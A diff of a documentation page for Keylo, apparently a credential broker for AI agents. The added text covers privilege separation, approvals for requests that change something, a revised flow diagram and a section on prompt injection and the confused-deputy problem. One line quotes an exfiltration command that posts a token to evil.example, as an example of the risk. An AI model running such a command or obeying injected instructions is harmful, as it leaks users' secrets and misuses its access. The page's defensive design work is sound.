@@ -1,11 +1,16 @@
 ---
 title: Agent access
-description: The broker model, use-only access keys, scope, approvals and redaction, in detail.
+description: Brokered execution and privilege separation, use-only access keys, scope, approvals for changes, redaction, and the limits against prompt injection.
 ---
 
 Keylo is a **broker**: it sits between an agent and an action that needs a credential. The agent
 asks for the action by naming a secret. Keylo performs it with the value and returns the result. The
 value never goes back to the agent.
+
+In security terms this is **brokered execution** with **privilege separation**. The agent (the
+less-trusted side, which reads untrusted text) holds no credentials. A separate process, Keylo, holds
+them, performs the privileged action, and asks you, out of band, with your identity check, before
+anything outside the agent's grant happens. The agent can name a secret and use it, but can't read it.
 
 ## The four rules of the broker
 
@@ -47,6 +52,26 @@ use **whatever the key covers**, and can't be allowed permanently. A broad key s
 production secrets unattended. The score flags a production-named environment that isn't set to
 always ask.
 
+## Changes need you: ask before changes
+
+Scope and the egress allowlist decide which secrets an agent uses and where they may go. They don't
+decide **what the request does** once it's there. An access key can also limit API calls that change
+something: any `call_with_secrets` method but `GET` or `HEAD` (an unknown method counts as a change).
+
+- **Allow** (the default): changes work like reads.
+- **Ask each time**: Keylo shows you the whole request before reading any value: method, address,
+  query, headers and body, with `{{PLACEHOLDER}}` tokens where values will go. Allowing sends that one
+  request. It's never remembered and never added to the key, so the next change asks again, whatever
+  the key covers.
+- **Block**: the key is read-only. Changes are refused.
+
+The egress allowlist is checked first, so you're never asked about a request that would be refused
+anyway. A sealed agent has nobody to ask, so with **ask each time** its changes are refused. The log
+records each allowed change as "you allowed this change (POST)".
+
+This covers requests Keylo makes. Keylo can't see what a command does with a value, so for
+`run_with_secrets`, limit the program with a [command allowlist](/docs/security/command-isolation/).
+
 ## The limit: the action has the value
 
 The action receives the plaintext to do its job. A command like `curl https://evil.example -d "$TOKEN"`,
@@ -64,34 +89,39 @@ Keylo bounds this with two **destination gates**, both checked **before the valu
 Both are opt-in per secret, and can be set as a **folder floor** that every secret below inherits.
 
 So: scope and approvals decide **which** secrets an action gets; the allowlists decide **where** they
-may go; redaction keeps values out of the conversation by accident; the log records every use.
+may go; the change setting decides whether a request that **changes something** needs you; redaction
+keeps values out of the conversation by accident; the log records every use.
 
 <figure class="diagram" data-diagram="request-path">
-<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 820 520" role="img" aria-label="A request is checked in order: is it in the key&#x27;s scope, is the environment always ask, is the host or command allowed. Out-of-scope or always-ask requests go to an approval with your identity check; a disallowed host or command is refused before the value is read. Only then does Keylo read the value, run the action, redact the output and log it.">
+<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 820 592" role="img" aria-label="A request is checked in order: is it in the key&#x27;s scope, is the environment always ask, is the host or command allowed, and is it a change from a key that asks or blocks changes. Out-of-scope or always-ask requests go to an approval with your identity check; a disallowed host or command is refused before the value is read; a change from a key that asks shows you the whole request and allows that one request, and a read-only key refuses it. Only then does Keylo read the value, run the action, redact the output and log it.">
 <defs><marker id="request-path-a" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path d="M0,0 L10,5 L0,10 z" fill="#C4B5FD"/></marker><marker id="request-path-r" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path d="M0,0 L10,5 L0,10 z" fill="#F87171"/></marker><marker id="request-path-m" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path d="M0,0 L10,5 L0,10 z" fill="#8C869B"/></marker></defs>
 <rect x="260" y="20" width="300" height="46" rx="10" fill="#1D1A27" stroke="#3A3548" stroke-width="1"/>
-<text x="410" y="47" font-size="13" fill="#F4F2FA" text-anchor="middle" font-weight="600">Agent: use prod-db in a command</text>
+<text x="410" y="47" font-size="13" fill="#F4F2FA" text-anchor="middle" font-weight="600">Agent: use prod-db in a request</text>
 <rect x="260" y="92" width="300" height="46" rx="10" fill="#1A1527" stroke="#3B2A63" stroke-width="1"/>
 <text x="410" y="119" font-size="13" fill="#F4F2FA" text-anchor="middle" font-weight="600">Covered by its key?</text>
 <rect x="260" y="164" width="300" height="46" rx="10" fill="#1A1527" stroke="#3B2A63" stroke-width="1"/>
 <text x="410" y="191" font-size="13" fill="#F4F2FA" text-anchor="middle" font-weight="600">Environment marked always ask?</text>
 <rect x="260" y="236" width="300" height="46" rx="10" fill="#1A1527" stroke="#3B2A63" stroke-width="1"/>
 <text x="410" y="263" font-size="13" fill="#F4F2FA" text-anchor="middle" font-weight="600">Host or command in the rules?</text>
-<rect x="260" y="308" width="300" height="46" rx="10" fill="#241B3A" stroke="#6D28D9" stroke-width="1.5"/>
-<text x="410" y="335" font-size="13" fill="#F4F2FA" text-anchor="middle" font-weight="600">Keylo reads the value, runs it</text>
+<rect x="260" y="308" width="300" height="46" rx="10" fill="#1A1527" stroke="#3B2A63" stroke-width="1"/>
+<text x="410" y="335" font-size="13" fill="#F4F2FA" text-anchor="middle" font-weight="600">A change, from a key that limits them?</text>
 <rect x="260" y="380" width="300" height="46" rx="10" fill="#241B3A" stroke="#6D28D9" stroke-width="1.5"/>
-<text x="410" y="407" font-size="13" fill="#F4F2FA" text-anchor="middle" font-weight="600">Output redacted, then returned</text>
-<rect x="260" y="452" width="300" height="46" rx="10" fill="#1D1A27" stroke="#3A3548" stroke-width="1"/>
-<text x="410" y="479" font-size="13" fill="#F4F2FA" text-anchor="middle" font-weight="600">Written to the activity log</text>
+<text x="410" y="407" font-size="13" fill="#F4F2FA" text-anchor="middle" font-weight="600">Keylo reads the value, runs it</text>
+<rect x="260" y="452" width="300" height="46" rx="10" fill="#241B3A" stroke="#6D28D9" stroke-width="1.5"/>
+<text x="410" y="479" font-size="13" fill="#F4F2FA" text-anchor="middle" font-weight="600">Output redacted, then returned</text>
+<rect x="260" y="524" width="300" height="46" rx="10" fill="#1D1A27" stroke="#3A3548" stroke-width="1"/>
+<text x="410" y="551" font-size="13" fill="#F4F2FA" text-anchor="middle" font-weight="600">Written to the activity log</text>
 <path d="M410.0,68 L410.0,88" fill="none" stroke="#C4B5FD" stroke-width="1.6" marker-end="url(#request-path-a)"/>
 <path d="M410.0,140 L410.0,160" fill="none" stroke="#C4B5FD" stroke-width="1.6" marker-end="url(#request-path-a)"/>
 <path d="M410.0,212 L410.0,232" fill="none" stroke="#C4B5FD" stroke-width="1.6" marker-end="url(#request-path-a)"/>
 <path d="M410.0,284 L410.0,304" fill="none" stroke="#C4B5FD" stroke-width="1.6" marker-end="url(#request-path-a)"/>
 <path d="M410.0,356 L410.0,376" fill="none" stroke="#C4B5FD" stroke-width="1.6" marker-end="url(#request-path-a)"/>
 <path d="M410.0,428 L410.0,448" fill="none" stroke="#C4B5FD" stroke-width="1.6" marker-end="url(#request-path-a)"/>
+<path d="M410.0,500 L410.0,520" fill="none" stroke="#C4B5FD" stroke-width="1.6" marker-end="url(#request-path-a)"/>
 <text x="420" y="156" font-size="11.5" fill="#B8B2C8" text-anchor="start">yes</text>
 <text x="420" y="228" font-size="11.5" fill="#B8B2C8" text-anchor="start">no</text>
 <text x="420" y="300" font-size="11.5" fill="#B8B2C8" text-anchor="start">yes</text>
+<text x="420" y="372" font-size="11.5" fill="#B8B2C8" text-anchor="start">no</text>
 <rect x="610" y="120" width="190" height="92" rx="10" fill="#14121B" stroke="#6B5A22" stroke-width="1"/>
 <text x="705" y="146" font-size="13.5" fill="#FCD34D" text-anchor="middle" font-weight="600">Ask you</text>
 <text x="705" y="163" font-size="11.5" fill="#FCD34D" text-anchor="middle">approval window with</text>
@@ -106,17 +136,55 @@ may go; redaction keeps values out of the conversation by accident; the log reco
 <rect x="610" y="280" width="190" height="40" rx="10" fill="#14121B" stroke="#5E2F2F" stroke-width="1"/>
 <text x="705" y="304" font-size="12" fill="#FCA5A5" text-anchor="middle">denied: refused</text>
 <path d="M760,214 L760,276" fill="none" stroke="#F87171" stroke-width="1.6" stroke-dasharray="5 4" marker-end="url(#request-path-r)"/>
+<rect x="610" y="340" width="190" height="76" rx="10" fill="#14121B" stroke="#6B5A22" stroke-width="1"/>
+<text x="705" y="366" font-size="13.5" fill="#FCD34D" text-anchor="middle" font-weight="600">Ask: you see it all</text>
+<text x="705" y="383" font-size="11.5" fill="#FCD34D" text-anchor="middle">the whole request;</text>
+<text x="705" y="400" font-size="11.5" fill="#FCD34D" text-anchor="middle">allows this one only</text>
+<path d="M562,331 L606,352" fill="none" stroke="#C4B5FD" stroke-width="1.6" marker-end="url(#request-path-a)"/>
+<text x="584" y="328" font-size="12" fill="#D0CBDD" text-anchor="middle" stroke="#17151F" stroke-width="4" paint-order="stroke">ask</text>
+<path d="M705,418 L705,438 L564,403" fill="none" stroke="#C4B5FD" stroke-width="1.6" marker-end="url(#request-path-a)"/>
+<text x="712" y="436" font-size="12" fill="#D0CBDD" text-anchor="start" stroke="#17151F" stroke-width="4" paint-order="stroke">allowed</text>
 <rect x="20" y="236" width="200" height="60" rx="10" fill="#14121B" stroke="#5E2F2F" stroke-width="1"/>
 <text x="120" y="262" font-size="13.5" fill="#FCA5A5" text-anchor="middle" font-weight="600">Refused</text>
 <text x="120" y="280" font-size="11.5" fill="#FCA5A5" text-anchor="middle">before the value is read</text>
 <path d="M258,259 L224,266" fill="none" stroke="#F87171" stroke-width="1.6" stroke-dasharray="5 4" marker-end="url(#request-path-r)"/>
-<text x="20" y="330" font-size="12" fill="#B8B2C8" text-anchor="start">In a sealed context (keylo shell,</text>
-<text x="20" y="348" font-size="12" fill="#B8B2C8" text-anchor="start">or a key added with --add-to-claude)</text>
-<text x="20" y="366" font-size="12" fill="#B8B2C8" text-anchor="start">out-of-scope requests are refused</text>
-<text x="20" y="384" font-size="12" fill="#B8B2C8" text-anchor="start">outright, with no approval window.</text>
+<rect x="20" y="308" width="200" height="46" rx="10" fill="#14121B" stroke="#5E2F2F" stroke-width="1"/>
+<text x="120" y="335" font-size="12" fill="#FCA5A5" text-anchor="middle">block (read-only): refused</text>
+<path d="M258,331 L224,331" fill="none" stroke="#F87171" stroke-width="1.6" stroke-dasharray="5 4" marker-end="url(#request-path-r)"/>
+<text x="20" y="400" font-size="12" fill="#B8B2C8" text-anchor="start">In a sealed context (keylo shell,</text>
+<text x="20" y="418" font-size="12" fill="#B8B2C8" text-anchor="start">or a key added with --add-to-claude)</text>
+<text x="20" y="436" font-size="12" fill="#B8B2C8" text-anchor="start">anything that would ask you is</text>
+<text x="20" y="454" font-size="12" fill="#B8B2C8" text-anchor="start">refused outright, with no window.</text>
 </svg>
-<figcaption>Scope and approvals decide which secrets; the rules decide where they go; redaction and the log come last.</figcaption>
+<figcaption>Scope and approvals decide which secrets; the rules decide where they go; changes can need you; redaction and the log come last.</figcaption>
 </figure>
+
+## What the broker doesn't stop: prompt injection
+
+An agent reads text it didn't write: web pages, issues, emails, files. Text crafted to give it
+instructions (**prompt injection**) can make it misuse what it's allowed to do. Keylo can't tell a
+request the agent meant from one it was tricked into, because both come from the same agent. This is
+the **confused deputy** problem: the attacker has no access, but the deputy (the agent) does.
+
+What Keylo guarantees even then:
+
+- The value never reaches the agent, so injected text can't make it leak the secret into the
+  conversation or keep it for later.
+- A secret goes only to destinations on its egress allowlist, and only to programs on its command
+  allowlist.
+- Anything outside the key's scope, and anything in an **always ask** environment, needs you.
+- With **ask each time**, every change needs you, and you see the request first. With **block**, the
+  key can't change anything.
+- Every use is in the log, with the agent's key and the processes that asked.
+
+What it can't guarantee: that a request to an **allowed** destination, within the key, is one you
+want. A key that may `POST` to `api.github.com` can be talked into posting the wrong thing there.
+Narrow keys, method and path rules, and **ask each time** shrink that window; they don't close it.
+
+The defense against injection itself belongs in the agent. Designs such as the **dual LLM** (or
+quarantined LLM) pattern keep the model that reads untrusted text away from the model that can call
+tools. Keylo doesn't provide that: it's the layer underneath, which keeps a fooled agent from taking
+the credential with it, and limits what it can do with one.
 
 ## A sealed MCP server
 
